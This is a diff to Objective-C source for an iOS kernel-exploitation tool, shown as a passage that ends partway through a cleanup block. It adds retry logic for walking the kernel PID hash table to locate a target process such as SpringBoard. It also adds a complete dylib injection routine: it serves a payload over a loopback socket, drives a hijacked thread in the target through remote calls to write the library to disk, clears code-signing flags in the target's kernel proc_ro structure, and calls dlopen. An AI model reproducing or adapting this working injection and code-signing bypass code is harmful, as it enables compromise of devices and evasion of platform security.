@@ -2,6 +2,7 @@
 
 #import "offsets_24a94425.h"
 
+#import <arpa/inet.h>
 #import <dlfcn.h>
 #import <errno.h>
 #import <mach/arm/thread_status.h>
@@ -9,13 +10,17 @@
 #import <mach/mach_port.h>
 #import <mach/task_info.h>
 #import <mach-o/dyld.h>
+#import <netinet/in.h>
 #import <objc/runtime.h>
+#import <poll.h>
 #import <pthread.h>
 #import <stdarg.h>
 #import <stdatomic.h>
 #import <signal.h>
 #import <sys/proc.h>
+#import <sys/socket.h>
 #import <sys/sysctl.h>
+#import <sys/time.h>
 #import <sys/ucontext.h>
 #import <stdlib.h>
 #import <unistd.h>
@@ -981,14 +986,34 @@ allproc:
 /* Resolve a process by name from the PID hash table.  The iPhone16,2 /
  * 24A446 allproc slot is not known exactly, while the PID hash descriptor
  * below has already been verified on-device.  Read the complete bucket
- * array in one worker read, then walk every bucket's p_hash chain. */
-static BOOL RCResolveProcByHashName(const char *wanted, uint64_t slide,
-                                    uint64_t *procOut, pid_t *pidOut,
-                                    NSError **error) {
+ * array, then walk every bucket's p_hash chain.  A single transient worker
+ * read failure previously truncated a chain (visited=370 after respring),
+ * so each link/field read is retried and the whole pass is retried. */
+static BOOL RCReadRetry(uint64_t address, void *value, size_t size,
+                        unsigned attempts, NSError **error,
+                        NSString *label) {
+    NSError *lastError = nil;
+    for (unsigned attempt = 0; attempt < attempts; ++attempt) {
+        NSError *readError = nil;
+        if (RCRead(address, value, size, &readError, label)) return YES;
+        lastError = readError;
+        if (attempt + 1 < attempts) usleep(2000);
+    }
+    if (error) *error = lastError ?: RCError(25, label);
+    return NO;
+}
+
+static BOOL RCResolveProcByHashNamePass(const char *wanted, uint64_t slide,
+                                        uint64_t *procOut, pid_t *pidOut,
+                                        unsigned *visitedOut,
+                                        unsigned *readErrorOut,
+                                        unsigned *chainErrorOut,
+                                        NSError **error) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     uint64_t descriptor = 0;
-    if (!RCRead64(o->pid_hash_descriptor + slide, &descriptor, error,
-                  @"PID hash descriptor")) return NO;
+    if (!RCReadRetry(o->pid_hash_descriptor + slide, &descriptor,
+                     sizeof(descriptor), 3, error,
+                     @"PID hash descriptor")) return NO;
     unsigned shift = (unsigned)((descriptor >> 48) & 0x3f);
     if (shift < 32 || shift > 63) {
         if (error) *error = RCError(21, @"invalid PID hash shift");
@@ -1006,44 +1031,105 @@ static BOOL RCResolveProcByHashName(const char *wanted, uint64_t slide,
     }
     uint64_t buckets[512] = {0};
     size_t bucketCount = (size_t)mask + 1;
-    if (!RCRead(table, buckets, bucketCount * sizeof(uint64_t),
-                error, @"PID hash bucket table")) return NO;
+    if (!RCReadRetry(table, buckets, bucketCount * sizeof(uint64_t), 3,
+                     error, @"PID hash bucket table")) return NO;
 
-    unsigned visited = 0;
+    unsigned visited = 0, readErrors = 0, chainErrors = 0;
     for (size_t bucket = 0; bucket < bucketCount; ++bucket) {
         uint64_t rawLink = buckets[bucket];
         for (unsigned chain = 0; chain < 64 && rawLink; ++chain) {
             uint64_t link = RCPointerForAccess(rawLink);
             if (!RCIsKernelPointer(link) ||
-                link < o->proc_pid_hash_link) break;
+                link < o->proc_pid_hash_link) {
+                ++chainErrors;
+                RCLog(gRCProcFindLogger,
+                      @"RC DUO PROC-FIND name_hash_chain_invalid wanted=%s bucket=%zu chain=%u raw=0x%016llx link=0x%016llx",
+                      wanted, bucket, chain,
+                      (unsigned long long)rawLink,
+                      (unsigned long long)link);
+                break;
+            }
             uint64_t proc = link - o->proc_pid_hash_link;
             ++visited;
             char name[17] = {0};
             uint32_t pid = 0;
             NSError *fieldError = nil;
-            if (RCRead(proc + o->proc_name, name, sizeof(name) - 1,
-                       &fieldError, @"PID hash proc.p_comm") &&
-                RCRead32(proc + o->proc_pid, &pid, &fieldError,
-                         @"PID hash proc.p_pid") &&
-                strncmp(name, wanted, sizeof(name) - 1) == 0) {
+            BOOL nameOK = NO, pidOK = NO;
+            for (unsigned retry = 0; retry < 3; ++retry) {
+                nameOK = RCReadRetry(proc + o->proc_name, name,
+                                     sizeof(name) - 1, 1, &fieldError,
+                                     @"PID hash proc.p_comm");
+                pidOK = RCReadRetry(proc + o->proc_pid, &pid,
+                                    sizeof(pid), 1, &fieldError,
+                                    @"PID hash proc.p_pid");
+                if (nameOK && pidOK) break;
+                usleep(2000);
+            }
+            if (!nameOK || !pidOK) {
+                ++readErrors;
                 RCLog(gRCProcFindLogger,
-                      @"RC DUO PROC-FIND name_hash_hit wanted=%s pid=%u proc=0x%016llx bucket=%zu chain=%u",
+                      @"RC DUO PROC-FIND name_hash_field_failed wanted=%s proc=0x%016llx bucket=%zu chain=%u name_ok=%d pid_ok=%d err=%@",
+                      wanted, (unsigned long long)proc, bucket, chain,
+                      nameOK, pidOK,
+                      fieldError.localizedDescription ?: @"?");
+            } else if (strncmp(name, wanted, sizeof(name) - 1) == 0) {
+                RCLog(gRCProcFindLogger,
+                      @"RC DUO PROC-FIND name_hash_hit wanted=%s pid=%u proc=0x%016llx bucket=%zu chain=%u visited=%u",
                       wanted, pid, (unsigned long long)proc,
-                      bucket, chain);
+                      bucket, chain, visited);
                 *procOut = proc;
                 if (pidOut) *pidOut = (pid_t)pid;
+                if (visitedOut) *visitedOut = visited;
+                if (readErrorOut) *readErrorOut = readErrors;
+                if (chainErrorOut) *chainErrorOut = chainErrors;
                 return YES;
             }
+            uint64_t next = 0;
             NSError *nextError = nil;
-            if (!RCRead64(link, &rawLink, &nextError,
-                          @"PID hash next")) break;
+            if (!RCReadRetry(link, &next, sizeof(next), 3, &nextError,
+                             @"PID hash next")) {
+                ++readErrors;
+                RCLog(gRCProcFindLogger,
+                      @"RC DUO PROC-FIND name_hash_next_failed wanted=%s bucket=%zu chain=%u link=0x%016llx err=%@",
+                      wanted, bucket, chain,
+                      (unsigned long long)link,
+                      nextError.localizedDescription ?: @"?");
+                break;
+            }
+            rawLink = next;
         }
     }
-    RCLog(gRCProcFindLogger,
-          @"RC DUO PROC-FIND name_hash_miss wanted=%s buckets=%zu visited=%u",
-          wanted, bucketCount, visited);
+    if (visitedOut) *visitedOut = visited;
+    if (readErrorOut) *readErrorOut = readErrors;
+    if (chainErrorOut) *chainErrorOut = chainErrors;
     if (error) *error = RCError(24, [NSString stringWithFormat:
-        @"process %s was absent from PID hash", wanted]);
+        @"process %s was absent from PID hash (visited=%u)", wanted,
+        visited]);
+    return NO;
+}
+
+static BOOL RCResolveProcByHashName(const char *wanted, uint64_t slide,
+                                    uint64_t *procOut, pid_t *pidOut,
+                                    NSError **error) {
+    NSError *lastError = nil;
+    for (unsigned attempt = 1; attempt <= 3; ++attempt) {
+        unsigned visited = 0, readErrors = 0, chainErrors = 0;
+        NSError *passError = nil;
+        if (RCResolveProcByHashNamePass(wanted, slide, procOut, pidOut,
+                                        &visited, &readErrors, &chainErrors,
+                                        &passError)) {
+            return YES;
+        }
+        lastError = passError;
+        RCLog(gRCProcFindLogger,
+              @"RC DUO PROC-FIND name_hash_miss wanted=%s attempt=%u/3 visited=%u read_errors=%u chain_errors=%u err=%@",
+              wanted, attempt, visited, readErrors, chainErrors,
+              passError.localizedDescription ?: @"?");
+        if (attempt < 3) usleep(50000);
+    }
+    if (error) *error = lastError ?: RCError(24,
+        [NSString stringWithFormat:@"process %s was absent from PID hash",
+         wanted]);
     return NO;
 }
 
@@ -1119,6 +1205,19 @@ static pid_t RCTargetPIDFromArguments(void) {
     if (index == NSNotFound || index + 1 >= arguments.count) return -1;
     NSInteger value = arguments[index + 1].integerValue;
     return value > 1 && value <= INT32_MAX ? (pid_t)value : -1;
+}
+
+static void RCTargetNameFromArguments(const char *fallback,
+                                      char *output, size_t outputSize) {
+    if (!output || outputSize == 0) return;
+    const char *name = (fallback && *fallback) ? fallback : "SpringBoard";
+    NSArray<NSString *> *arguments = NSProcessInfo.processInfo.arguments;
+    NSUInteger index = [arguments indexOfObject:@"--rc-target-name"];
+    if (index != NSNotFound && index + 1 < arguments.count) {
+        const char *argument = arguments[index + 1].UTF8String;
+        if (argument && *argument) name = argument;
+    }
+    snprintf(output, outputSize, "%s", name);
 }
 
 static BOOL RCResolvePortKobject(uint64_t selfTask, mach_port_t name,
@@ -9657,7 +9756,620 @@ static BOOL RCDuoRunOverlay(
     return YES;
 }
 
+typedef struct {
+    const uint8_t *data;
+    size_t size;
+    int listenFd;
+    pthread_t thread;
+    BOOL threadStarted;
+    _Atomic int stop;
+    _Atomic int served;
+    uint16_t port;
+    char message[512];
+    size_t messageLength;
+} RCDuoPayloadServer;
+
+static void *RCDuoPayloadServerThread(void *rawServer) {
+    RCDuoPayloadServer *server = rawServer;
+    while (!atomic_load_explicit(&server->stop, memory_order_acquire)) {
+        struct pollfd descriptor = { .fd = server->listenFd, .events = POLLIN };
+        int ready = poll(&descriptor, 1, 100);
+        if (ready <= 0) continue;
+        int client = accept(server->listenFd, NULL, NULL);
+        if (client < 0) {
+            if (errno == EINTR) continue;
+            break;
+        }
+        int one = 1;
+        setsockopt(client, SOL_SOCKET, SO_NOSIGPIPE, &one, sizeof(one));
+        struct timeval sendTimeout = { .tv_sec = 3, .tv_usec = 0 };
+        setsockopt(client, SOL_SOCKET, SO_SNDTIMEO,
+                   &sendTimeout, sizeof(sendTimeout));
+        size_t sent = 0;
+        while (sent < server->size &&
+               !atomic_load_explicit(&server->stop, memory_order_acquire)) {
+            ssize_t count = send(client, server->data + sent,
+                                 server->size - sent, 0);
+            if (count > 0) {
+                sent += (size_t)count;
+                continue;
+            }
+            if (count < 0 && errno == EINTR) continue;
+            break;
+        }
+        if (sent == server->size) {
+            struct timeval receiveTimeout = { .tv_sec = 2, .tv_usec = 0 };
+            setsockopt(client, SOL_SOCKET, SO_RCVTIMEO,
+                       &receiveTimeout, sizeof(receiveTimeout));
+            while (server->messageLength < sizeof(server->message) - 1) {
+                ssize_t count = recv(client,
+                    server->message + server->messageLength,
+                    sizeof(server->message) - 1 - server->messageLength, 0);
+                if (count > 0) {
+                    server->messageLength += (size_t)count;
+                    continue;
+                }
+                if (count < 0 && errno == EINTR) continue;
+                break;
+            }
+            server->message[server->messageLength] = '\0';
+        }
+        close(client);
+        atomic_store_explicit(&server->served,
+            sent == server->size ? 1 : -1, memory_order_release);
+        break;
+    }
+    return NULL;
+}
+
+static BOOL RCDuoPayloadServerStart(RCDuoPayloadServer *server,
+                                    const uint8_t *data, size_t size,
+                                    NSError **error) {
+    memset(server, 0, sizeof(*server));
+    server->listenFd = -1;
+    server->data = data;
+    server->size = size;
+    if (!data || size == 0) {
+        if (error) *error = RCError(210, @"empty payload for injection");
+        return NO;
+    }
+    int fd = socket(AF_INET, SOCK_STREAM, 0);
+    if (fd < 0) {
+        if (error) *error = RCError(210, [NSString stringWithFormat:
+            @"payload listener socket failed errno=%d", errno]);
+        return NO;
+    }
+    struct sockaddr_in address = {0};
+    address.sin_len = sizeof(address);
+    address.sin_family = AF_INET;
+    address.sin_port = 0;
+    address.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+    if (bind(fd, (struct sockaddr *)&address, sizeof(address)) != 0) {
+        int bindError = errno;
+        close(fd);
+        if (error) *error = RCError(211, [NSString stringWithFormat:
+            @"payload listener bind failed errno=%d", bindError]);
+        return NO;
+    }
+    socklen_t length = sizeof(address);
+    if (getsockname(fd, (struct sockaddr *)&address, &length) != 0 ||
+        listen(fd, 1) != 0) {
+        int listenError = errno;
+        close(fd);
+        if (error) *error = RCError(212, [NSString stringWithFormat:
+            @"payload listener setup failed errno=%d", listenError]);
+        return NO;
+    }
+    server->listenFd = fd;
+    server->port = ntohs(address.sin_port);
+    int createResult = pthread_create(&server->thread, NULL,
+                                      RCDuoPayloadServerThread, server);
+    if (createResult != 0) {
+        close(fd);
+        server->listenFd = -1;
+        if (error) *error = RCError(213, [NSString stringWithFormat:
+            @"payload listener thread failed errno=%d", createResult]);
+        return NO;
+    }
+    server->threadStarted = YES;
+    return YES;
+}
+
+static void RCDuoPayloadServerStop(RCDuoPayloadServer *server) {
+    if (!server) return;
+    atomic_store_explicit(&server->stop, 1, memory_order_release);
+    if (server->listenFd >= 0) shutdown(server->listenFd, SHUT_RDWR);
+    if (server->threadStarted) {
+        pthread_join(server->thread, NULL);
+        server->threadStarted = NO;
+    }
+    if (server->listenFd >= 0) {
+        close(server->listenFd);
+        server->listenFd = -1;
+    }
+}
+
+static BOOL RCDuoResolveRemoteSymbol(const char *name, uint64_t *address,
+                                     NSError **error) {
+    void *symbol = dlsym(RTLD_DEFAULT, name);
+    if (!symbol) {
+        if (error) *error = RCError(214, [NSString stringWithFormat:
+            @"shared-cache symbol %s was unavailable", name]);
+        return NO;
+    }
+    *address = (uint64_t)(uintptr_t)symbol;
+    return YES;
+}
+
+static BOOL RCDuoCallRemote(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    uint64_t function, uint64_t a0, uint64_t a1, uint64_t a2,
+    uint64_t a3, uint64_t *result, krw_log_block_t logger,
+    NSError **error, NSString *label) {
+    uint64_t arguments[4] = { a0, a1, a2, a3 };
+    return RCDuoRemoteDispatch(
+        signer, targetThread, targetOriginalOptions, exceptionPort,
+        pending, pendingActive, function, arguments, 4, NULL, 0,
+        result, logger, error, label);
+}
+
+static BOOL RCDuoRemoteSpill(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    uint64_t targetAddress, const uint8_t *bytes, size_t size,
+    uint64_t setjmpFn, krw_log_block_t logger, NSError **error) {
+    enum { kSpillBytes = 80 };
+    size_t spills = (size + kSpillBytes - 1) / kSpillBytes;
+    for (size_t spill = 0; spill < spills; ++spill) {
+        uint64_t registers[10] = {0};
+        size_t offset = spill * kSpillBytes;
+        size_t amount = size - offset;
+        if (amount > kSpillBytes) amount = kSpillBytes;
+        memcpy(registers, bytes + offset, amount);
+        uint64_t arguments[1] = { targetAddress + offset };
+        if (!RCDuoRemoteDispatch(
+                signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, setjmpFn,
+                arguments, 1, registers, 10, NULL, logger, error,
+                [NSString stringWithFormat:@"inject-spill-%zu", spill])) {
+            return NO;
+        }
+    }
+    return YES;
+}
+
+static BOOL RCDuoInjectDylibBody(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    uint64_t targetProc, pid_t targetPID,
+    const uint8_t *payload, size_t payloadSize,
+    krw_log_block_t logger, NSError **error) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    NSError *operationError = nil;
+    RCDuoPayloadServer server = {0};
+    BOOL serverStarted = NO;
+    BOOL success = NO;
+    BOOL csflagsPatched = NO;
+    uint64_t ro = 0, rawRo = 0;
+    uint64_t originalQword = 0, readbackQword = 0;
+    uint32_t originalFlags = 0, patchedFlags = 0;
+    int32_t fileFd = -1, sockFd = -1;
+    uint64_t getenvFn = 0, strcpyFn = 0, strcatFn = 0, mallocFn = 0;
+    uint64_t setjmpFn = 0, openFn = 0, writeFn = 0, readFn = 0;
+    uint64_t closeFn = 0, socketFn = 0, connectFn = 0, dlopenFn = 0;
+    uint64_t dlerrorFn = 0, strlenFn = 0;
+    uint64_t scratch = 0, pathBuffer = 0, remoteBuffer = 0;
+    uint64_t envResult = 0, callResult = 0, handle = 0;
+    uint64_t basePointer = 0, suffixAddress = 0;
+    const char *envSource = "TMPDIR";
+    size_t received = 0, written = 0;
+    unsigned readCalls = 0, writeCalls = 0;
+    BOOL readOK = NO, sessionEnded = NO;
+    uint8_t table[0x80];
+    memset(table, 0, sizeof(table));
+
+    if (!RCDuoPayloadServerStart(&server, payload, payloadSize,
+                                 &operationError)) goto cleanup;
+    serverStarted = YES;
+    uint16_t payloadPort = server.port;
+    RCLog(logger,
+          @"RC DUO INJECT begin target_pid=%d bytes=%zu loopback_port=%u",
+          targetPID, payloadSize, payloadPort);
+
+    if (!RCDuoResolveRemoteSymbol("getenv", &getenvFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("strcpy", &strcpyFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("strcat", &strcatFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("malloc", &mallocFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("open", &openFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("write", &writeFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("read", &readFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("close", &closeFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("socket", &socketFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("connect", &connectFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("dlopen", &dlopenFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("dlerror", &dlerrorFn, &operationError) ||
+        !RCDuoResolveRemoteSymbol("strlen", &strlenFn, &operationError)) {
+        goto cleanup;
+    }
+    if (!RCDuoResolveRemoteSymbol("setjmp", &setjmpFn, NULL)) {
+        if (!RCDuoResolveRemoteSymbol("_setjmp", &setjmpFn,
+                                      &operationError)) goto cleanup;
+    }
+
+    memcpy(table + 0x00, "HOME", 5);
+    memcpy(table + 0x10, "TMPDIR", 7);
+    const char *tmpSuffix = "/mirsa_live_edit.dylib";
+    const char *homeSuffix = "/tmp/mirsa_live_edit.dylib";
+    memcpy(table + 0x20, tmpSuffix, strlen(tmpSuffix) + 1);
+    memcpy(table + 0x40, homeSuffix, strlen(homeSuffix) + 1);
+    table[0x70] = 16;   /* sockaddr_in.sin_len */
+    table[0x71] = 2;    /* AF_INET */
+    table[0x72] = (uint8_t)(payloadPort >> 8);
+    table[0x73] = (uint8_t)(payloadPort & 0xff);
+    table[0x74] = 127;  /* 127.0.0.1 */
+    table[0x75] = 0;
+    table[0x76] = 0;
+    table[0x77] = 1;
+
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, mallocFn,
+            0x400, 0, 0, 0, &scratch, logger, &operationError,
+            @"inject-malloc-scratch")) goto cleanup;
+    scratch &= kDuoUserVAMask;
+    if (!scratch) {
+        operationError = RCError(215,
+            @"target malloc returned null for injection scratch");
+        goto cleanup;
+    }
+    if (!RCDuoRemoteSpill(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, scratch, table,
+            sizeof(table), setjmpFn, logger,
+            &operationError)) goto cleanup;
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, mallocFn,
+            0x400, 0, 0, 0, &pathBuffer, logger, &operationError,
+            @"inject-malloc-path")) goto cleanup;
+    pathBuffer &= kDuoUserVAMask;
+    if (!pathBuffer) {
+        operationError = RCError(215,
+            @"target malloc returned null for injection path");
+        goto cleanup;
+    }
+
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, getenvFn,
+            scratch + 0x10, 0, 0, 0, &envResult, logger,
+            &operationError, @"inject-getenv-tmpdir")) goto cleanup;
+    basePointer = envResult & kDuoUserVAMask;
+    suffixAddress = scratch + 0x20;
+    if (!basePointer) {
+        envSource = "HOME";
+        suffixAddress = scratch + 0x40;
+        if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, getenvFn,
+                scratch + 0x00, 0, 0, 0, &envResult, logger,
+                &operationError, @"inject-getenv-home")) goto cleanup;
+        basePointer = envResult & kDuoUserVAMask;
+    }
+    if (!basePointer) {
+        operationError = RCError(216,
+            @"target getenv returned neither TMPDIR nor HOME");
+        goto cleanup;
+    }
+    RCLog(logger,
+          @"RC DUO INJECT target_env source=%s ptr=0x%016llx path_buf=0x%016llx target_pid=%d",
+          envSource, basePointer, pathBuffer, targetPID);
+
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, strcpyFn,
+            pathBuffer, basePointer, 0, 0, &callResult, logger,
+            &operationError, @"inject-strcpy-home")) goto cleanup;
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, strcatFn,
+            pathBuffer, suffixAddress, 0, 0, &callResult, logger,
+            &operationError, @"inject-strcat-path")) goto cleanup;
+
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, openFn,
+            pathBuffer, 0x601, 0644, 0, &callResult, logger,
+            &operationError, @"inject-open-dylib")) goto cleanup;
+    fileFd = (int32_t)(uint32_t)callResult;
+    if (fileFd < 0) {
+        operationError = RCError(217, [NSString stringWithFormat:
+            @"target open failed fd=%d path_source=%s",
+            fileFd, envSource]);
+        goto cleanup;
+    }
+    RCLog(logger,
+          @"RC DUO INJECT file_open fd=%d path_source=%s target_pid=%d",
+          fileFd, envSource, targetPID);
+
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, socketFn,
+            2, 1, 0, 0, &callResult, logger,
+            &operationError, @"inject-socket")) goto cleanup;
+    sockFd = (int32_t)(uint32_t)callResult;
+    if (sockFd < 0) {
+        operationError = RCError(218, [NSString stringWithFormat:
+            @"target socket failed fd=%d", sockFd]);
+        goto cleanup;
+    }
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, connectFn,
+            (uint64_t)(uint32_t)sockFd, scratch + 0x70, 16, 0,
+            &callResult, logger, &operationError,
+            @"inject-connect")) goto cleanup;
+    if ((int32_t)(uint32_t)callResult != 0) {
+        operationError = RCError(218, [NSString stringWithFormat:
+            @"target connect failed result=%d port=%u",
+            (int32_t)(uint32_t)callResult, payloadPort]);
+        goto cleanup;
+    }
+    RCLog(logger,
+          @"RC DUO INJECT payload_connect port=%u target_pid=%d",
+          payloadPort, targetPID);
+
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, mallocFn,
+            (uint64_t)payloadSize, 0, 0, 0, &callResult, logger,
+            &operationError, @"inject-malloc-payload")) goto cleanup;
+    remoteBuffer = callResult & kDuoUserVAMask;
+    if (!remoteBuffer) {
+        operationError = RCError(219,
+            @"target malloc returned null for payload buffer");
+        goto cleanup;
+    }
+    while (received < payloadSize) {
+        uint64_t readResult = 0;
+        NSString *label = [NSString stringWithFormat:
+            @"inject-read-%u", readCalls];
+        if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, readFn,
+                (uint64_t)(uint32_t)sockFd, remoteBuffer + received,
+                (uint64_t)(payloadSize - received), 0, &readResult,
+                logger, &operationError, label)) goto cleanup;
+        int64_t count = (int64_t)readResult;
+        if (count <= 0) {
+            operationError = RCError(219, [NSString stringWithFormat:
+                @"target read failed call=%u count=%lld received=%zu",
+                readCalls, (long long)count, received]);
+            goto cleanup;
+        }
+        received += (size_t)count;
+        ++readCalls;
+        if (readCalls > 4096) {
+            operationError = RCError(219,
+                @"target read exceeded call budget");
+            goto cleanup;
+        }
+    }
+    RCLog(logger,
+          @"RC DUO INJECT payload_read bytes=%zu calls=%u served=%d target_pid=%d",
+          received, readCalls, atomic_load(&server.served), targetPID);
+
+    while (written < payloadSize) {
+        uint64_t writeResult = 0;
+        NSString *label = [NSString stringWithFormat:
+            @"inject-write-%u", writeCalls];
+        if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, writeFn,
+                (uint64_t)(uint32_t)fileFd, remoteBuffer + written,
+                (uint64_t)(payloadSize - written), 0, &writeResult,
+                logger, &operationError, label)) goto cleanup;
+        int64_t count = (int64_t)writeResult;
+        if (count <= 0) {
+            operationError = RCError(220, [NSString stringWithFormat:
+                @"target write failed call=%u count=%lld written=%zu",
+                writeCalls, (long long)count, written]);
+            goto cleanup;
+        }
+        written += (size_t)count;
+        ++writeCalls;
+        if (writeCalls > 1024) {
+            operationError = RCError(220,
+                @"target write exceeded call budget");
+            goto cleanup;
+        }
+    }
+    RCLog(logger,
+          @"RC DUO INJECT payload_write bytes=%zu calls=%u target_pid=%d",
+          written, writeCalls, targetPID);
+
+    if (fileFd >= 0) {
+        if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, closeFn,
+                (uint64_t)(uint32_t)fileFd, 0, 0, 0, &callResult,
+                logger, &operationError, @"inject-close-file")) goto cleanup;
+        fileFd = -1;
+    }
+
+    if (!RCReadSessionBegin(&operationError,
+                            @"inject csflags read")) goto cleanup;
+    readOK = RCRead64(targetProc + o->proc_ro, &rawRo,
+                      &operationError, @"inject proc_ro");
+    if (readOK) {
+        ro = RCPointerForAccess(rawRo);
+        if (!RCIsKernelPointer(ro)) {
+            readOK = NO;
+            operationError = RCError(221, [NSString stringWithFormat:
+                @"target proc_ro pointer was invalid: 0x%016llx", rawRo]);
+        }
+    }
+    if (readOK) {
+        readOK = RCRead64(ro + 0x20, &originalQword,
+                          &operationError, @"inject csflags qword");
+    }
+    NSError *sessionError = nil;
+    sessionEnded = RCReadSessionEnd(&sessionError,
+                                    @"inject csflags read");
+    if (!sessionEnded && !operationError) operationError = sessionError;
+    if (!readOK || !sessionEnded) {
+        if (!operationError) operationError = RCError(221,
+            @"target proc_ro/csflags read failed");
+        goto cleanup;
+    }
+    originalFlags = (uint32_t)(originalQword >> 32);
+    patchedFlags = originalFlags & ~(UINT32_C(0x2000) | UINT32_C(0x10));
+    RCLog(logger,
+          @"RC DUO INJECT csflags target_pid=%d proc=0x%016llx ro=0x%016llx before=0x%08x after=0x%08x clear_mask=0x00002010",
+          targetPID, targetProc, ro, originalFlags, patchedFlags);
+    if (patchedFlags != originalFlags) {
+        uint64_t patchedQword = (originalQword & UINT64_C(0xffffffff)) |
+            ((uint64_t)patchedFlags << 32);
+        if (!RCWrite64(ro + 0x20, patchedQword, &operationError,
+                       @"inject csflags clear") ||
+            !RCQuiesceTransport(180000, logger, &operationError,
+                                @"inject-csflags-clear")) {
+            goto cleanup;
+        }
+        csflagsPatched = YES;
+        if (!RCReadSessionBegin(&operationError,
+                                @"inject csflags verify")) goto cleanup;
+        readOK = RCRead64(ro + 0x20, &readbackQword,
+                          &operationError, @"inject csflags verify");
+        sessionError = nil;
+        sessionEnded = RCReadSessionEnd(&sessionError,
+                                        @"inject csflags verify");
+        if (!sessionEnded && !operationError) operationError = sessionError;
+        if (!readOK || !sessionEnded || readbackQword != patchedQword) {
+            if (!operationError) operationError = RCError(222,
+                @"target csflags patch did not verify");
+            goto cleanup;
+        }
+        RCLog(logger,
+              @"RC DUO INJECT csflags_verified address=0x%016llx value=0x%016llx",
+              ro + 0x20, readbackQword);
+    }
+
+    if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, dlopenFn,
+            pathBuffer, 2, 0, 0, &handle, logger, &operationError,
+            @"inject-dlopen")) goto cleanup;
+    uint64_t canonicalHandle = handle & kDuoUserVAMask;
+    if (!handle || !canonicalHandle) {
+        uint64_t errorString = 0, errorLength = 0;
+        if (RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, dlerrorFn,
+                0, 0, 0, 0, &errorString, logger, NULL,
+                @"inject-dlerror")) {
+            errorString &= kDuoUserVAMask;
+            if (errorString &&
+                RCDuoCallRemote(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, strlenFn, errorString, 0, 0, 0,
+                    &errorLength, logger, NULL,
+                    @"inject-dlerror-length") &&
+                errorLength > 0 && errorLength < 500 && sockFd >= 0) {
+                (void)RCDuoCallRemote(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, writeFn,
+                    (uint64_t)(uint32_t)sockFd, errorString,
+                    errorLength, 0, &callResult, logger, NULL,
+                    @"inject-dlerror-write");
+            }
+        }
+        if (sockFd >= 0) {
+            uint64_t ignored = 0;
+            (void)RCDuoCallRemote(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, closeFn, (uint64_t)(uint32_t)sockFd,
+                0, 0, 0, &ignored, logger, NULL,
+                @"inject-close-socket-failure");
+            sockFd = -1;
+        }
+        operationError = RCError(223, [NSString stringWithFormat:
+            @"target dlopen returned null handle=0x%016llx", handle]);
+        goto cleanup;
+    }
+    if (sockFd >= 0) {
+        if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, closeFn,
+                (uint64_t)(uint32_t)sockFd, 0, 0, 0, &callResult,
+                logger, &operationError, @"inject-close-socket")) goto cleanup;
+        sockFd = -1;
+    }
+    RCLog(logger,
+          @"RC DUO INJECT dlopen=PASS handle=0x%016llx target_pid=%d path_source=%s",
+          handle, targetPID, envSource);
+    success = YES;
+
+cleanup:
+    if (*pendingActive) {
+        if (fileFd >= 0) {
+            uint64_t ignored = 0;
+            (void)RCDuoCallRemote(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, closeFn, (uint64_t)(uint32_t)fileFd,
+                0, 0, 0, &ignored, logger, NULL,
+                @"cleanup-close-file");
+            fileFd = -1;
+        }
+        if (sockFd >= 0) {
+            uint64_t ignored = 0;
+            (void)RCDuoCallRemote(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, closeFn, (uint64_t)(uint32_t)sockFd,
